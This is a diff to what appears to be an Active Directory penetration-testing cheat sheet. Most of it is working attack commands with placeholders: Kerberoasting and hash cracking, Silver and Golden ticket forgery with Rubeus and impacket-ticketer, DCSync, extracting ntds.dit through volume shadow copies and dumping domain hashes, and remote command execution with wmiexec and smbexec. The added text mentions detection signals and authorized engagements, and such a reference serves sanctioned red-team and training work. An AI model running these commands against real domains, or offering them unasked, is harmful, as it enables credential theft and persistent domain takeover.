@@ -57,6 +57,8 @@ faketime 'now + 8 hours' impacket-GetUserSPNs -dc-ip <RHOST> -request <DOMAIN>/<
 hashcat -m 13100 hashes.kerberoast /PATH/TO/WORDLIST -r /usr/share/hashcat/rules/best64.rule                               # crack Kerberoast hashes
 ```
 
+Kerberoasting requests service tickets for accounts with SPNs and tests the ticket-derived material offline. A high volume of service-ticket requests, especially RC4-HMAC (etype 23) requests for privileged user-backed SPNs, is a useful detection signal; it is not proof of compromise by itself.
+
 ### Silver Tickets
 
 ```bash
@@ -68,6 +70,14 @@ mimikatz                                     # kerberos::golden /sid:<SID> /doma
 klist                                        # confirm injected silver ticket
 ```
 
+A Silver Ticket is a forged service ticket for a specific SPN and is keyed with that service account's secret. It does not require the KDC to issue the ticket, but the target service may perform additional validation. Example Rubeus form:
+
+```powershell
+Rubeus.exe silver /service:cifs/<HOST> /rc4:<SERVICE_ACCOUNT_NT_HASH> /sid:<DOMAIN_SID> /user:<TICKET_USER> /ptt
+klist
+dir \\<HOST>\c$
+```
+
 ### Golden Tickets
 
 ```bash
@@ -76,12 +86,23 @@ mimikatz                      # kerberos::golden /user:Administrator /domain:<DO
 .\PsExec.exe \\<RHOST> cmd    # use hostname, not IP
 ```
 
+Golden Tickets are forged TGTs. The `krbtgt` account's NT hash or AES key is the relevant KDC key; the domain name and domain SID are also needed. A compromised KDC key can be used to forge ticket authorization data (PAC) with chosen group membership. With Impacket, select the generated ccache using `KRB5CCNAME`:
+
+```bash
+impacket-ticketer -domain <DOMAIN> -domain-sid <DOMAIN_SID> -nthash <KRBTGT_NT_HASH> Administrator
+export KRB5CCNAME=Administrator.ccache
+```
+
+The normal TGT lifetime is commonly 10 hours, subject to domain policy. Forged-ticket acceptance depends on the target's PAC/KDC validation behavior and patch level; do not assume that an arbitrary username or group set will be accepted.
+
 ### DCSync
 
 ```bash
 mimikatz                                                                                     # lsadump::dcsync /user:<DOMAIN>\Administrator          # DCSync Administrator with Mimikatz
 impacket-secretsdump -just-dc-user Administrator <DOMAIN>/<USERNAME>:"<PASSWORD>"@<RHOST>    # DCSync one user with Impacket
 ```
+
+DCSync abuses directory replication rights; Domain Admin membership is one way to have them, but is not a technical requirement. Request only the account material needed for the authorized objective. The `krbtgt` hash enables Golden Ticket forgery.
 
 ### Pass the Hash
 
@@ -107,12 +128,26 @@ winrs -r:<RHOST> -u:<USERNAME> -p:<PASSWORD> "powershell -nop -w hidden -e <B64>
 
 ### Volume Shadow Copy (ntds.dit)
 
-```bash
-vshadow.exe -nw -p C:                                                                         # create C: volume shadow copy
-copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy2\windows\ntds\ntds.dit C:\ntds.dit.bak    # copy ntds.dit from shadow copy
+```cmd
+vssadmin.exe list shadows                                                                     # inspect existing snapshots first
+vssadmin.exe create shadow /for=C:                                                            # create only if no suitable snapshot exists and permitted
+copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy<N>\windows\ntds\ntds.dit C:\ntds.dit.bak    # copy ntds.dit from the selected shadow copy
 reg.exe save hklm\system C:\system.bak                                                        # save SYSTEM hive
+```
+
+```bash
 impacket-secretsdump -ntds ntds.dit.bak -system system.bak LOCAL                              # dump domain hashes offline
 ```
+
+Check for a usable existing snapshot before creating one. If no suitable copy exists and the engagement permits it, `vssadmin create shadow /for=C:` can create a snapshot; use the actual `HarddiskVolumeShadowCopy<N>` identifier reported by the system. NTDSUtil's Install From Media (IFM) workflow is an administrative backup method that can include the directory database and registry hives; handle the resulting files as credential material.
+
+### DCShadow
+
+DCShadow temporarily registers a rogue domain controller and uses directory replication to push changes. Its replicated changes may not have the usual originating write events on the target DC. Detection can include directory-service object creation/deletion events (including event IDs 5137 and 5141), unexpected DC registrations, and replication metadata; absence of one event is not proof that no change occurred.
+
+### Skeleton Key
+
+Skeleton Key is an in-memory domain-controller modification that can accept a known alternate password while existing user passwords continue to work. It generally must be applied to each relevant DC and is removed by a reboot unless another mechanism restores it. Treat it as high-impact persistence and include it only in an explicitly authorized test.
 
 ## AD CS (Active Directory Certificate Services)
 
@@ -354,8 +389,11 @@ impacket-GetUserSPNs <DOMAIN>/<USERNAME>:<PASSWORD> -dc-ip <RHOST> -request     
 impacket-lookupsid <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                             # enumerate SIDs and users
 impacket-secretsdump <DOMAIN>/<USERNAME>@<RHOST>                                                      # dump remote secrets
 impacket-secretsdump -sam SAM -security SECURITY -system SYSTEM LOCAL                                 # dump local hives offline
+impacket-wmiexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST> whoami                                       # run a one-off command through WMI
+impacket-wmiexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST> "net user <USERNAME>"                        # query an account on the remote Windows host
 impacket-psexec <USERNAME>@<RHOST>                                                                    # execute shell with PsExec
 impacket-wmiexec <DOMAIN>/<USERNAME>@<RHOST> -k -no-pass                                              # execute shell with Kerberos WMI
+impacket-smbexec <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                               # execute commands over SMB
 impacket-smbclient <DOMAIN>/<USERNAME>:<PASSWORD>@<RHOST>                                             # connect to SMB with Impacket
 impacket-ntlmrelayx -t ldap://<RHOST> --no-wcf-server --escalate-user <USERNAME>                      # relay NTLM to LDAP and grant rights
 impacket-findDelegation <DOMAIN>/<USERNAME> -hashes :<HASH>                                           # enumerate delegation with hash
@@ -365,6 +403,8 @@ impacket-getTGT <DOMAIN>/<USERNAME>:<PASSWORD>                                  
 export KRB5CCNAME=<USERNAME>.ccache                        # select Kerberos ccache
 impacket-psexec <DOMAIN>/<USERNAME>@<RHOST> -k -no-pass    # PsExec using Kerberos ticket
 ```
+
+`smbexec` returns command output through a share. Depending on the mode, it may write output to a target share or use a locally hosted SMB server; server mode commonly needs permission to bind TCP/445. `smbclient` is for interactive share/file operations, not command execution.
 
 ## bloodyAD
 
